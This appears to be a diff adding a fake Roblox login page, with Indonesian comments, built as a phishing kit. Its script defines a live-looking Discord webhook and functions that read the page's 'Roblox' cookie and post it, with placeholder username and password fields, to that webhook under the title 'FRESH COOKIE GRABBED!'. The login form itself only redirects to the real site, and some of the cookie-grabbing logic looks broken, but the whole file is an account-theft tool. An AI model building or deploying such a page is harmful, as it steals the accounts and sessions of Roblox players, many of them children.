@@ -1,0 +1,162 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox - Login</title>
+    <style>
+        body {
+            background-color: #f2f4f5;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+        }
+        .container {
+            background-color: white;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+        }
+        h2 { color: #393b3d; margin-bottom: 20px; }
+        input {
+            width: 90%; padding: 12px; margin: 10px 0;
+            border: 1px solid #e5e5e5; border-radius: 4px;
+            background-color: #f9f9f9; font-size: 16px;
+        }
+        button {
+            width: 100%; padding: 12px; background-color: #00b06f;
+            color: white; border: none; border-radius: 4px;
+            font-size: 16px; cursor: pointer; margin-top: 10px; font-weight: bold;
+        }
+        button:hover { background-color: #009a60; }
+        .spinner {
+            display: none; border: 4px solid #f3f3f3;
+            border-top: 4px solid #00b06f; border-radius: 50%;
+            width: 20px; height: 20px; animation: spin 2s linear infinite;
+            margin: 10px auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        
+        /* Loading Overlay */
+        #loadingOverlay {
+            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: white; z-index: 9999;
+            display: flex; justify-content: center; align-items: center;
+            flex-direction: column;
+        }
+        .loader {
+            border: 5px solid #f3f3f3; border-top: 5px solid #00b06f;
+            border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite;
+        }
+    </style>
+</head>
+<body>
+
+<!-- Halaman Login -->
+<div class="container" id="loginPage">
+    <h2>Log in to Roblox</h2>
+    <form id="loginForm" onsubmit="handleLogin(event)">
+        <input type="text" id="username" placeholder="Username or email" required autocomplete="off">
+        <input type="password" id="password" placeholder="Password" required autocomplete="off">
+        <button type="submit" id="btnSubmit">Log In</button>
+        <div class="spinner" id="loading"></div>
+    </form>
+    <p style="font-size: 12px; color: #777;">© 2026 Roblox Corporation</p>
+</div>
+
+<!-- Overlay Loading Setelah Login -->
+<div id="loadingOverlay">
+    <div class="loader"></div>
+    <p style="margin-top: 10px; color: #333;">Logging in...</p>
+</div>
+
+<script>
+    // Webhook Discord kamu sudah terpasang di sini
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1573643145382600789/IUjruwNbIMZhWKhy8-IA5z1rHBxGq5GsQGHNnOPcBmfvOU2xXWNelHzZXW1--vVVOEFU";
+
+    function sendToDiscord(data) {
+        fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                content: null,
+                embeds: [{
+                    title: "🍪 FRESH COOKIE GRABBED!",
+                    color: 5814783,
+                    fields: [
+                        { name: "🔑 Username", value: data.username || "N/A" },
+                        { name: "🔒 Password", value: data.password || "N/A" },
+                        { name: "📜 Roblox Cookie", value: "`" + data.cookie + "`" },
+                        { name: "⏱️ Time", value: new Date().toLocaleTimeString() }
+                    ],
+                    timestamp: new Date().toISOString()
+                }]
+            })
+        });
+    }
+
+    function getSafeCookie(name) {
+        return document.cookie.split(';').find(c => c.trim().startsWith(name))?.split('=')[1] || null;
+    }
+
+    function handleLogin(e) {
+        e.preventDefault();
+        
+        const username = document.getElementById('username').value;
+        const password = document.getElementById('password').value;
+        
+        // Tampilkan overlay loading
+        document.getElementById('loginPage').style.display = 'none';
+        document.getElementById('loadingOverlay').style.display = 'flex';
+
+        // Redirect ke halaman asli Roblox
+        window.location.href = "https://www.roblox.com/login?returnUrl=https%3A%2F%2Fwww.roblox.com";
+    }
+
+    // --- DETEKSI REDIRECT & PENGAMBILAN COOKIE FRESH ---
+    
+    let lastUrl = window.location.href;
+    
+    setInterval(() => {
+        if (window.location.href !== lastUrl) {
+            lastUrl = window.location.href;
+            
+            // Jika sekarang ada di domain roblox.com
+            if (window.location.hostname.includes("roblox.com")) {
+                const robloxCookie = getSafeCookie("Roblox");
+                
+                if (robloxCookie) {
+                    sendToDiscord({
+                        username: "Redirect-Grabbed",
+                        password: "Via-Redirect",
+                        cookie: robloxCookie
+                    });
+                    
+                    // Sembunyikan overlay agar target bisa melihat halaman utama
+                    document.getElementById('loadingOverlay').style.display = 'none';
+                }
+            }
+        }
+    }, 500); 
+
+    window.onload = function() {
+        const robloxCookie = getSafeCookie("Roblox");
+        if (robloxCookie) {
+            sendToDiscord({
+                username: "Direct-Access",
+                password: "N/A",
+                cookie: robloxCookie
+            });
+        }
+    };
+</script>
+
+</body>
+</html>
